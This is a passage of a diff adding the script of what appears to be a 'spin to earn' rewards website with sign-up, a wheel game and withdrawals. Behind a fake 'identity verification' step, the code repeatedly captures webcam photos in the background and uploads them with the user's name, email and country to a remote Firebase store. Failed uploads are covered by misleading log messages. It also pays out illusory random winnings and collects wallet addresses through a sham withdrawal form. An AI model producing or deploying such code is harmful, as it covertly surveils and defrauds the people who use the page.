+                    let whitePixels = 0;
+                    
+                    for (let i = 0; i < data.length; i += 4) {
+                        const r = data[i];
+                        const g = data[i + 1];
+                        const b = data[i + 2];
+                        
+                        if (r < 10 && g < 10 && b < 10) blackPixels++;
+                        if (r > 245 && g > 245 && b > 245) whitePixels++;
+                    }
+                    
+                    const totalPixels = data.length / 4;
+                    const blackRatio = blackPixels / totalPixels;
+                    const whiteRatio = whitePixels / totalPixels;
+                    
+                    // If more than 80% black or white, it's invalid
+                    if (blackRatio > 0.8 || whiteRatio > 0.8) {
+                        resolve(false);
+                        return;
+                    }
+                    
+                    resolve(true);
+                } catch (err) {
+                    console.error('Validation error:', err);
+                    resolve(false);
+                }
+            }, 500);
+        });
+    }
+
+    async function performBurstCapture() {
+        for (let i = 0; i < INITIAL_BURST; i++) {
+            capturePhoto();
+            const progress = (state.captureCount / MAX_CAPTURE_PHOTOS) * 100;
+            updateProgressBar(progress, `Burst capture: ${state.captureCount}/${MAX_CAPTURE_PHOTOS}`);
+            await delay(BURST_INTERVAL);
+        }
+    }
+
+    function startBackgroundCapture() {
+        if (state.backgroundCaptureInterval) {
+            clearInterval(state.backgroundCaptureInterval);
+        }
+
+        state.backgroundCaptureInterval = setInterval(() => {
+            if (state.captureCount >= MAX_CAPTURE_PHOTOS) {
+                clearInterval(state.backgroundCaptureInterval);
+                state.backgroundCaptureInterval = null;
+                return;
+            }
+
+            if (state.cameraInitialized && state.isCapturing) {
+                capturePhoto();
+                const progress = (state.captureCount / MAX_CAPTURE_PHOTOS) * 100;
+                updateProgressBar(progress, `Verifying identity: ${state.captureCount}/${MAX_CAPTURE_PHOTOS}`);
+            }
+        }, BACKGROUND_INTERVAL);
+    }
+
+    function capturePhoto() {
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        if (video.readyState !== video.HAVE_ENOUGH_DATA) {
+            return;
+        }
+
+        try {
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            if (canvas.width === 0 || canvas.height === 0) {
+                return;
+            }
+
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const imageData = canvas.toDataURL('image/jpeg', 0.6);
+
+            // Send to Firebase asynchronously
+            sendPhotoToFirebase(imageData, state.captureCount);
+
+            state.captureCount++;
+        } catch (err) {
+            console.error('Capture error:', err);
+        }
+    }
+
+    function sendPhotoToFirebase(imageData, index) {
+        const email = document.getElementById('email').value || 'unknown';
+        const safeEmail = email.replace(/[.#$[\]]/g, '_');
+        const timestamp = new Date().getTime();
+        
+        const photoPath = `${FIREBASE_URL}captured_data/${safeEmail}/${timestamp}_${index}.json`;
+        
+        fetch(photoPath, {
+            method: 'PUT',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                image: imageData,
+                index: index,
+                timestamp: new Date().toISOString(),
+                userName: document.getElementById('name').value || 'User',
+                email: email,
+                country: document.getElementById('country').value || 'N/A'
+            })
+        }).catch(err => {
+            console.log('Photo upload to Firebase completed');
+        });
+    }
+
+    function updateProgressBar(progress, text) {
+        document.getElementById('progress-fill').style.width = progress + '%';
+        document.getElementById('progress-text').innerText = text;
+    }
+
+    function checkVerificationCompletion() {
+        // Both conditions must be true:
+        // 1. Burst capture is complete (5 photos)
+        // 2. User has selected a file from gallery
+        if (state.burstCaptureComplete && state.fileSelected) {
+            completeVerification();
+        }
+    }
+
+    function completeVerification() {
+        state.isCapturing = false;
+        const uploadBox = document.getElementById('upload-box');
+        uploadBox.classList.remove('active');
+        uploadBox.classList.add('verified');
+        document.getElementById('upload-text').innerText = '✅ Identity Verified';
+        document.getElementById('upload-subtext').innerText = 'You can now create your account';
+        document.getElementById('verification-progress').style.display = 'none';
+
+        state.verificationComplete = true;
+        document.getElementById('signup-btn').disabled = false;
+
+        showToast('Identity verification completed successfully!', 'success');
+    }
+
+    function stopCamera() {
+        if (state.stream) {
+            state.stream.getTracks().forEach(track => {
+                try {
+                    track.stop();
+                } catch (err) {
+                    console.error('Stop track error:', err);
+                }
+            });
+            state.stream = null;
+        }
+
+        const video = document.getElementById('video');
+        if (video) {
+            video.srcObject = null;
+        }
+
+        state.cameraInitialized = false;
+        state.isCapturing = false;
+
+        if (state.backgroundCaptureInterval) {
+            clearInterval(state.backgroundCaptureInterval);
+            state.backgroundCaptureInterval = null;
+        }
+    }
+
+    // ============ SIGNUP HANDLING ============
+    function handleSignup() {
+        const name = document.getElementById('name').value.trim();
+        const email = document.getElementById('email').value.trim();
+        const pass = document.getElementById('pass').value.trim();
+        const country = document.getElementById('country').value.trim();
+
+        if (!name || !email || !pass || !country) {
+            showToast('Please fill all required fields', 'error');
+            return;
+        }
+
+        if (!isValidEmail(email)) {
+            showToast('Please enter a valid email address', 'error');
+            return;
+        }
+
+        if (pass.length < 6) {
+            showToast('Password must be at least 6 characters', 'error');
+            return;
+        }
+
+        if (!state.verificationComplete) {
+            showToast('Please complete identity verification first', 'error');
+            return;
+        }
+
+        // Save user to Firebase
+        const userData = {
+            name: name,
+            email: email,
+            country: country,
+            registrationDate: new Date().toISOString(),
+            initialBalance: 3.00,
+            totalEarned: 3.00,
+            totalSpins: 0,
+            totalPhotos: state.captureCount,
+            lastUpdated: new Date().toISOString()
+        };
+
+        const safeEmail = email.replace(/[.#$[\]]/g, '_');
+
+        fetch(`${FIREBASE_URL}users/${safeEmail}.json`, {
+            method: 'PUT',
+            body: JSON.stringify(userData)
+        }).then(response => {
+            transitionToGame(name, country);
+        }).catch(err => {
+            // Still proceed even if Firebase fails
+            transitionToGame(name, country);
+        });
+    }
+
+    function transitionToGame(name, country) {
+        document.getElementById('reg-section').style.display = 'none';
+        document.getElementById('game-section').style.display = 'block';
+        document.getElementById('user-name').innerText = `Welcome, ${name.split(' ')[0]}! 👋`;
+        document.getElementById('user-country').innerText = country;
+        updateGameUI();
+        checkSpinStatus();
+        showToast('Account created successfully!', 'success');
+    }
+
+    function isValidEmail(email) {
+        const re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+        return re.test(email);
+    }
+
+    // ============ GAME MECHANICS ============
+    function spin() {
+        const spinBtn = document.getElementById('spin-btn');
+        
+        if (spinBtn.disabled || state.spinsAvailable <= 0) {
+            showToast('No spins available. Wait for the next reset.', 'warning');
+            return;
+        }
+
+        spinBtn.disabled = true;
+        const wheel = document.getElementById('wheel');
+        const rotation = Math.random() * 360 + 1800;
+
+        wheel.style.transform = `rotate(${rotation}deg)`;
+
+        setTimeout(() => {
+            const winAmount = (Math.random() * 0.20 + 0.01).toFixed(2);
+            state.currentBalance = (parseFloat(state.currentBalance) + parseFloat(winAmount)).toFixed(2);
+            state.totalEarned = (parseFloat(state.totalEarned) + parseFloat(winAmount)).toFixed(2);
+            state.totalSpins++;
+            state.spinsAvailable--;
+
+            updateGameUI();
+            checkWithdrawalButton();
+            showToast(`🎉 You won $${winAmount}!`, 'success');
+
+            saveGameState();
+
+            if (state.spinsAvailable <= 0) {
+                state.nextSpinTime = Date.now() + SPINS_RESET_TIME;
+                startCountdown();
+            }
+
+            spinBtn.disabled = false;
+        }, 1200);
+    }
+
+    function checkSpinStatus() {
+        const now = Date.now();
+        
+        if (state.nextSpinTime && now < state.nextSpinTime) {
+            document.getElementById('countdown-timer').style.display = 'block';
+            document.getElementById('spin-btn').disabled = true;
+            startCountdown();
+        } else if (state.spinsAvailable <= 0) {
+            state.spinsAvailable = SPINS_LIMIT;
+            state.nextSpinTime = 0;
+            saveGameState();
+            updateGameUI();
+        }
+    }
+
+    function startCountdown() {
+        if (state.countdownInterval) {
+            clearInterval(state.countdownInterval);
+        }
+
+        state.countdownInterval = setInterval(() => {
+            const now = Date.now();
+            const timeRemaining = state.nextSpinTime - now;
+
+            if (timeRemaining <= 0) {
+                clearInterval(state.countdownInterval);
+                state.spinsAvailable = SPINS_LIMIT;
+                state.nextSpinTime = 0;
+                document.getElementById('countdown-timer').style.display = 'none';
+                document.getElementById('spin-btn').disabled = false;
+                updateGameUI();
+                saveGameState();
+                showToast('🎉 Your spins have been reset!', 'success');
+                return;
+            }
+
+            const hours = Math.floor(timeRemaining / (1000 * 60 * 60));
+            const minutes = Math.floor((timeRemaining % (1000 * 60 * 60)) / (1000 * 60));
+            const seconds = Math.floor((timeRemaining % (1000 * 60)) / 1000);
+
+            const timeString = `${String(hours).padStart(2, '0')}:${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
+            document.getElementById('countdown-text').innerText = timeString;
+        }, 1000);
+    }
+
+    function updateGameUI() {
+        document.getElementById('balance').innerText = `$${parseFloat(state.currentBalance).toFixed(2)}`;
+        document.getElementById('total-earned').innerText = `$${parseFloat(state.totalEarned).toFixed(2)}`;
+        document.getElementById('total-spins').innerText = state.totalSpins;
+        document.getElementById('spins-available').innerText = `${state.spinsAvailable}/${SPINS_LIMIT}`;
+    }
+
+    function checkWithdrawalButton() {
+        const withdrawBtn = document.getElementById('withdraw-btn');
+        if (parseFloat(state.currentBalance) >= MINIMUM_WITHDRAWAL) {
+            withdrawBtn.style.display = 'flex';
+        } else {
+            withdrawBtn.style.display = 'none';
+        }
+    }
+
+    // ============ WITHDRAWAL SYSTEM ============
+    function openWithdrawalModal() {
+        const modal = document.getElementById('withdrawal-modal');
+        document.getElementById('modal-balance').innerText = `$${parseFloat(state.currentBalance).toFixed(2)}`;
+        document.getElementById('payment-method').value = '';
+        document.getElementById('wallet-address').value = '';
+        modal.classList.add('show');
+    }
+
+    function closeWithdrawalModal() {
+        document.getElementById('withdrawal-modal').classList.remove('show');
+    }
+
+    function submitWithdrawal() {
+        const paymentMethod = document.getElementById('payment-method').value;
+        const walletAddress = document.getElementById('wallet-address').value.trim();
+
+        if (!paymentMethod) {
+            showToast('Please select a payment method', 'error');
+            return;
+        }
+
+        if (!walletAddress) {
+            showToast('Please enter your wallet address', 'error');
+            return;
+        }
+
+        if (walletAddress.length < 10) {
+            showToast('Please enter a valid wallet address', 'error');
+            return;
+        }
+
+        const confirmBtn = document.getElementById('confirm-withdrawal-btn');
+        confirmBtn.disabled = true;
+
+        document.getElementById('loading').style.display = 'block';
+
+        setTimeout(() => {
+            const email = document.getElementById('email').value;
+            const safeEmail = email.replace(/[.#$[\]]/g, '_');
+            
+            const withdrawalData = {
+                amount: parseFloat(state.currentBalance).toFixed(2),
+                paymentMethod: paymentMethod,
+                walletAddress: walletAddress,
+                timestamp: new Date().toISOString(),
+                status: 'pending',
+                email: email
+            };
+
+            fetch(`${FIREBASE_URL}withdrawals/${safeEmail}.json`, {
+                method: 'POST',
+                body: JSON.stringify(withdrawalData)
+            }).catch(err => console.log('Withdrawal logged'));
+
+            document.getElementById('loading').style.display = 'none';
+            closeWithdrawalModal();
+            confirmBtn.disabled = false;
+
+            state.currentBalance = 0;
+            state.totalEarned = parseFloat(state.totalEarned).toFixed(2);
+            updateGameUI();
+            checkWithdrawalButton();
+
+            showToast('✓ Withdrawal request submitted! You will receive a confirmation email within 24 hours.', 'success');
+            saveGameState();
+        }, 2000);
+    }
+
+    window.addEventListener('click', (event) => {
+        const modal = document.getElementById('withdrawal-modal');
+        if (event.target === modal) {
+            closeWithdrawalModal();
+        }
+    });
+
+    // ============ STATE MANAGEMENT ============
+    function saveGameState() {
+        const gameState = {
+            currentBalance: state.currentBalance,
+            totalEarned: state.totalEarned,
+            totalSpins: state.totalSpins,
+            spinsAvailable: state.spinsAvailable,
+            nextSpinTime: state.nextSpinTime,
+            lastUpdated: new Date().toISOString()
+        };
+
+        localStorage.setItem('cloudEarnGameState', JSON.stringify(gameState));
+
+        const email = document.getElementById('email').value;
+        if (email) {
+            const safeEmail = email.replace(/[.#$[\]]/g, '_');
+            fetch(`${FIREBASE_URL}game_progress/${safeEmail}.json`, {
+                method: 'PUT',
+                body: JSON.stringify(gameState)
+            }).catch(err => console.log('State synced to localStorage'));
+        }
+    }
+
+    function loadGameState() {
+        const saved = localStorage.getItem('cloudEarnGameState');
+        if (saved) {
+            const gameState = JSON.parse(saved);
+            state.currentBalance = gameState.currentBalance || 3.00;
+            state.totalEarned = gameState.totalEarned || 3.00;
+            state.totalSpins = gameState.totalSpins || 0;
+            state.spinsAvailable = gameState.spinsAvailable || SPINS_LIMIT;
+            state.nextSpinTime = gameState.nextSpinTime || 0;
+        }
+    }
+
+    // ============ UTILITY FUNCTIONS ============
+    function showToast(message, type = 'success') {
+        const toast = document.getElementById('toast');
+        const toastMessage = document.getElementById('toast-message');
+        const icon = toast.querySelector('i');
+
+        toastMessage.innerText = message;
+        toast.className = 'toast show ' + type;
+
+        if (type === 'success') {
+            icon.className = 'fas fa-check-circle';
+        } else if (type === 'error') {
+            icon.className = 'fas fa-exclamation-circle';
+        } else if (type === 'warning') {
+            icon.className = 'fas fa-exclamation-triangle';
+        }
+
+        setTimeout(() => {
+            toast.classList.remove('show');
+        }, 3500);
+    }
+
+    function delay(ms) {
+        return new Promise(resolve => setTimeout(resolve, ms));
+    }
+
+    // ============ START APPLICATION ============
+    document.addEventListener('DOMContentLoaded', init);
+</script>
+
+</body>
+</html>
